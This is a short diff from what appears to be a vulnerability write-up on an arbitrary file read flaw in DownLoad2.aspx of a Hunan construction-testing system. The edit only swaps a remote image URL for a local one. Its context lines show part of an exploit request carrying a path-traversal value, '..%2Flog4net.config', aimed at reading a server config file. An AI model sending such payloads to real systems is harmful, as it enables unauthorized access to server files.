@@ -23,4 +23,4 @@ Content-Length: 30
 path=..%2Flog4net.config&Name=
 ```
 
-![湖南建研检测系统存在DownLoad2.aspx任意文件读取漏洞](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406022022928.png)
+![湖南建研检测系统存在DownLoad2.aspx任意文件读取漏洞](images/V8n81202406022022928.png)
